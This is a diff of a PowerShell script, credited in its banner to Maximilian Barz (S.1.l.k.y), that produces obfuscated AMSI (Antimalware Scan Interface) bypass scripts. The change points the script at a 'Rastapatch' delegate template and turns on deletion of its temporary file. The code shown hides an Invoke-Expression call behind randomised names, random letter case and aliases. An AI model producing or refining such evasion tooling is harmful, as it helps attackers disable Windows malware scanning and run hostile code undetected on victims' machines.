@@ -1,7 +1,7 @@
 # Define the path to bypass_obfuscation_template.txt
-$templatePath = ".\bypass_obfuscation_template_minified.txt"
+$templatePath = ".\Rastapatch-Delegate-Template.ps1"
 #Output Filepath and name
-$outfile = ".\obfuscated-bypass-HB.ps1"
+$outfile = ".\obfuscated-bypass-rastapatch.ps1"
 #Change if the script to obfuscate has over 1000 lines of Code
 $len = 1000
 
@@ -80,9 +80,9 @@ $RandomCode = '$'+$obfuscatedName3+' = ' + $RandomIEX + ' ; New-Alias -name '+$o
 $RandomCode = ($RandomCode -split "" | %{if(@(0..1) | Get-Random){$_.toUpper()}else{$_.toLower()}}) -join "" ; 
 $content = $content + $RandomCode
 
-Write-Host "Obfuscated Fire and Forget Amsi bypasses using" -ForegroundColor Red ;
-Write-Host "HardWare Breakpoints by Maximilian Barz (S.1.l.k.y)" -ForegroundColor Red ;
+Write-Host "Obfuscated Fire and Forget Amsi bypasses" -ForegroundColor Red ;
+Write-Host "by Maximilian Barz (S.1.l.k.y)" -ForegroundColor Red ;
 Write-Host "[Obfuscation completed]" -ForegroundColor Green ;
 
 $content | out-file $outfile;
-#rm $tempfilepath;
+rm $tempfilepath;
